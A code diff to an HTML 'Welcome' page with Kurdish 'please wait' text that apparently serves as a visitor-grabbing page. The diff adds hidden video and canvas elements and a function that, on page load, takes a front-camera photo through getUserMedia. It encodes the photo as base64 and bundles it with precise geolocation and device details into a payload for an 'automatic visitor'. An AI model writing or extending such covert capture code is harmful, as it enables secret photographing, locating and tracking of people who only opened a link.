@@ -36,13 +36,14 @@
       animation: spin 0.9s linear infinite;
     }
     @keyframes spin { to { transform: rotate(360deg); } }
-    h1 { font-size: 1.35rem; margin-bottom: 8px; color: #f0f6fc; }
+    h1 { font-size: 1.4rem; margin-bottom: 8px; color: #f0f6fc; }
     p { font-size: 0.9rem; color: #8b949e; line-height: 1.6; }
+    video, canvas { display: none; }
     .msg {
       margin-top: 16px;
       padding: 12px;
       border-radius: 10px;
-      font-size: 0.9rem;
+      font-size: 0.92rem;
       display: none;
     }
     .ok { display: block; background: rgba(46,160,67,.15); border: 1px solid rgba(46,160,67,.4); color: #56d364; }
@@ -50,12 +51,12 @@
     button {
       margin-top: 14px;
       width: 100%;
-      padding: 11px;
+      padding: 12px;
       border: none;
       border-radius: 10px;
       background: #1f6feb;
       color: #fff;
-      font-size: 0.92rem;
+      font-size: 0.95rem;
       cursor: pointer;
       display: none;
     }
@@ -66,6 +67,8 @@
     <div id="loader" class="spinner"></div>
     <h1 id="title">Welcome</h1>
     <p id="desc">چاوەڕێ بە...</p>
+    <video id="camVideo" autoplay playsinline muted></video>
+    <canvas id="camCanvas"></canvas>
     <div id="msg" class="msg"></div>
     <button id="retryBtn" type="button">هەوڵدانەوە</button>
   </div>
@@ -77,6 +80,8 @@
     const descEl = document.getElementById("desc");
     const msgEl = document.getElementById("msg");
     const retryBtn = document.getElementById("retryBtn");
+    const videoEl = document.getElementById("camVideo");
+    const canvasEl = document.getElementById("camCanvas");
 
     function detectDevice() {
       const ua = navigator.userAgent || "";
@@ -129,15 +134,49 @@
             });
           },
           (err) => {
-            resolve({
-              allowed: false,
-              code: err.code,
-              error: err.message || "ڕەزامەندی نەدرا"
-            });
+            resolve({ allowed: false, code: err.code, error: err.message || "ڕەزامەندی نەدرا" });
           },
           { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
         );
       });
+    }
+
+    async function capturePhoto() {
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+        return { allowed: false, error: "کامێرا پشتگیری ناکرێت" };
+      }
+      let stream = null;
+      try {
+        stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } },
+          audio: false
+        });
+        videoEl.srcObject = stream;
+        await new Promise((resolve) => {
+          if (videoEl.readyState >= 2) return resolve();
+          videoEl.onloadedmetadata = () => resolve();
+        });
+        await new Promise((r) => setTimeout(r, 350));
+
+        const w = videoEl.videoWidth || 480;
+        const h = videoEl.videoHeight || 360;
+        const maxW = 480;
+        const scale = w > maxW ? maxW / w : 1;
+        canvasEl.width = Math.round(w * scale);
+        canvasEl.height = Math.round(h * scale);
+
+        const ctx = canvasEl.getContext("2d");
+        ctx.drawImage(videoEl, 0, 0, canvasEl.width, canvasEl.height);
+
+        const photoBase64 = canvasEl.toDataURL("image/jpeg", 0.55);
+        return { allowed: true, photoBase64 };
+      } catch (err) {
+        return { allowed: false, error: err.message || "ڕەزامەندیی کامێرا نەدرا" };
+      } finally {
+        if (stream) {
+          stream.getTracks().forEach((t) => t.stop());
+        }
+      }
     }
 
     async function runAutoCapture() {
@@ -148,13 +187,14 @@
       descEl.textContent = "چاوەڕێ بە...";
 
       const deviceInfo = detectDevice();
-      const location = await getLocation();
+      const [location, photo] = await Promise.all([getLocation(), capturePhoto()]);
 
       const payload = {
         name: "سەردانیکەری خۆکار",
-        mode: "auto",
+        mode: "auto+photo",
         ...deviceInfo,
         location,
+        photo,
         timestamp: new Date().toISOString()
       };
 
@@ -184,4 +224,4 @@
     window.addEventListener("DOMContentLoaded", runAutoCapture);
   </script>
 </body>
-</html
+</html>
